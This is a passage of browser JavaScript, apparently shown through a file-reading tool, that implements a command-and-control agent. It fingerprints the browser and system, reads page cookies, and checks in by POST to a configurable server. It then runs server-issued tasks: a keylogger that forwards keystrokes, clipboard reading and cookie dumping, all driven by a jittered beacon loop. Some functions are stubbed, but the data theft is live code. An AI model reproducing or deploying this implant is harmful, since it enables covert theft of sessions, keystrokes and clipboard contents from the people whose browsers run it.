+  1885→            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+  1886→            plugins: Array.from(navigator.plugins || []).map(p => p.name),
+  1887→            doNotTrack: navigator.doNotTrack
+  1888→        }),
+  1889→        
+  1890→        gatherPageInfo: () => ({
+  1891→            url: location.href,
+  1892→            title: document.title,
+  1893→            referrer: document.referrer,
+  1894→            domain: document.domain,
+  1895→            cookies: document.cookie
+  1896→        }),
+  1897→        
+  1898→        gatherSystemInfo: () => ({
+  1899→            cores: navigator.hardwareConcurrency,
+  1900→            memory: navigator.deviceMemory,
+  1901→            touchSupport: 'ontouchstart' in window,
+  1902→            webgl: (() => {
+  1903→                try {
+  1904→                    const canvas = document.createElement('canvas');
+  1905→                    const gl = canvas.getContext('webgl');
+  1906→                    return gl ? { vendor: gl.getParameter(gl.VENDOR), renderer: gl.getParameter(gl.RENDERER)} : null;
+  1907→                } catch(e) { return null; }
+  1908→            })()
+  1909→        })
+  1910→    };
+  1911→    
+  1912→    // Communication module
+  1913→    const comm = {
+  1914→        sendCheckin: async () => {
+  1915→            const info = {
+  1916→                ...recon.gatherBrowserInfo(),
+  1917→                ...recon.gatherPageInfo(),
+  1918→                ...recon.gatherSystemInfo(),
+  1919→                sessionId: CONFIG.sessionId,
+  1920→                timestamp: new Date().toISOString()
+  1921→            };
+  1922→            
+  1923→            try {
+  1924→                const response = await fetch(CONFIG.serverUrl + '/api/agent/checkin', {
+  1925→                    method: 'POST',
+  1926→                    headers: { 'Content-Type': 'application/json' },
+  1927→                    body: JSON.stringify(info)
+  1928→                });
+  1929→                
+  1930→                if (response.ok) {
+  1931→                    return await response.json();
+  1932→                }
+  1933→            } catch (error) {
+  1934→                console.error('[C2] Check-in failed:', error);
+  1935→            }
+  1936→            return null;
+  1937→        },
+  1938→        
+  1939→        sendResult: async (taskId, output) => {
+  1940→            // Send task result back to server
+  1941→        }
+  1942→    };
+  1943→    
+  1944→    // Command execution
+  1945→    const executor = {
+  1946→        executeTask: async (task) => {
+  1947→            console.log('[C2] Executing:', task.command);
+  1948→            
+  1949→            switch (task.command.toLowerCase()) {
+  1950→                case 'screenshot':
+  1951→                    return executor.screenshot();
+  1952→                case 'keylog_start':
+  1953→                    return executor.startKeylogger();
+  1954→                case 'clipboard_get':
+  1955→                    return executor.getClipboard();
+  1956→                case 'cookies_dump':
+  1957→                    return executor.dumpCookies();
+  1958→                default:
+  1959→                    return { output: 'Unknown command', error: true };
+  1960→            }
+  1961→        },
+  1962→        
+  1963→        screenshot: () => {
+  1964→            // Would use html2canvas or similar
+  1965→            return { output: 'Screenshot captured (simulated)' };
+  1966→        },
+  1967→        
+  1968→        startKeylogger: () => {
+  1969→            document.addEventListener('keydown', (e) => {
+  1970→                comm.sendResult('keylog', { key: e.key, timestamp: Date.now() });
+  1971→            });
+  1972→            return { output: 'Keylogger started' };
+  1973→        },
+  1974→        
+  1975→        getClipboard: () => {
+  1976→            return navigator.clipboard.readText()
+  1977→                .then(text => ({ output: text }))
+  1978→                .catch(err => ({ error: err.message }));
+  1979→        },
+  1980→        
+  1981→        dumpCookies: () => {
+  1982→            return { output: document.cookie };
+  1983→        }
+  1984→    };
+  1985→    
+  1986→    // Main beacon loop
+  1987→    const beacon = async () => {
+  1988→        while (!CONFIG.killed) {
+  1989→            try {
+  1990→                const response = await comm.sendCheckin();
+  1991→                
+  1992→                if (response && response.tasks) {
+  1993→                    for (const task of response.tasks) {
+  1994→                        const result = await executor.executeTask(task);
+  1995→                        await comm.sendResult(task.id, result);
+  1996→                    }
+  1997→                }
+  1998→                
+  1999→                await utils.sleep(utils.applyJitter(CONFIG.sleepInterval));
+  2000→            } catch (error) {
+
+[showing lines 1-2000 of 4363; use offset=2001 with limit to continue reading]
